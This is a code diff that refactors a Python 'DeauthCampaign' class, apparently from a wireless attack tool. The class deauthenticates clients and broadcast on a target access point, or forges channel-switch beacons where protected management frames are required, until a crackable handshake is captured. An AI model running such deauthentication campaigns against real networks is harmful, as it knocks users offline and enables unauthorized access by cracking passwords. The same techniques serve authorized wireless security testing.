@@ -189,7 +189,6 @@ class DeauthCampaign(Campaign):
 
     def __init__(self, array: WlanArray, ap: AccessPoint, log: Optional[Callable[[str], None]] = None):
         super().__init__(array, ap, log)
-        self.target = ap
         self.client_acks = 0
         self.client_sent = 0
         self.bcast_sent = 0
@@ -198,7 +197,7 @@ class DeauthCampaign(Campaign):
         self._captures_before_start: set[tuple[str, bytes]] = set()
 
     def _crackable_captures(self) -> set[tuple[str, bytes]]:
-        ap = self.array.access_points.get(self.target.bssid.lower())
+        ap = self.array.access_points.get(self.ap.bssid.lower())
         if ap is None:
             return set()
         return crackable_captures(ap)
@@ -208,16 +207,16 @@ class DeauthCampaign(Campaign):
         return bool(self._crackable_captures() - self._captures_before_start)
 
     def _target_clients(self) -> list[str]:
-        target = self.target.bssid.lower()
+        target = self.ap.bssid.lower()
         own = self.array.forged_macs
         return [mac for mac, c in self.array.clients.items()
                 if (c.bssid or "").lower() == target and mac not in own]
 
     def _csa_frame(self) -> Optional[bytes]:
-        beacon = self.target.last_beacon_frame
+        beacon = self.ap.last_beacon_frame
         if not beacon:
             return None
-        channel = self.target.channel
+        channel = self.ap.channel
         return build_csa_beacon(beacon, csa_target_channel(channel), from_channel=channel)
 
     async def _send_csa_burst(self, iface, frame: bytes) -> None:
@@ -233,7 +232,7 @@ class DeauthCampaign(Campaign):
 
     async def _loop(self) -> None:
         self._captures_before_start = self._crackable_captures()
-        deauth_allowed = self.target.pmf_posture in (PmfPosture.DISABLED, PmfPosture.OPTIONAL)
+        deauth_allowed = self.ap.pmf_posture in (PmfPosture.DISABLED, PmfPosture.OPTIONAL)
         csa = self._csa_frame()
         if not deauth_allowed and csa is None:
             self.log(treelog.leaf("PMF required or invalid and no beacon captured: nothing to send"))
@@ -242,21 +241,21 @@ class DeauthCampaign(Campaign):
             self.log(treelog.leaf("PMF required or invalid: CSA only"))
         else:
             self.log(treelog.leaf(f"targeting {len(self._target_clients())} client(s) + broadcast"))
-        async with self.array.lease(channel=self.target.channel, active_monitor=False) as iface:
+        async with self.array.lease(channel=self.ap.channel, active_monitor=False) as iface:
             while not self.stopped and not self._new_capture():
                 if deauth_allowed:
                     for mac in self._target_clients():
                         if self.stopped or self._new_capture():
                             break
                         self.log(f"Deauthing client [cyan]{mac}[/cyan]…")
-                        res = await deauth_client(iface, self.target.bssid, mac, rounds=BURST_ROUNDS)
+                        res = await deauth_client(iface, self.ap.bssid, mac, rounds=BURST_ROUNDS)
                         self.client_sent += res.total_sent
                         self.client_acks += res.total_acked
                         await self._settle()
                     if self.stopped or self._new_capture():
                         break
                     self.log("Deauthing [cyan]broadcast[/cyan]…")
-                    self.bcast_sent += await deauth_broadcast(iface, self.target.bssid,
+                    self.bcast_sent += await deauth_broadcast(iface, self.ap.bssid,
                                                               count=BCAST_COUNT)
                     await self._settle()
                 if self.stopped or self._new_capture() or csa is None:
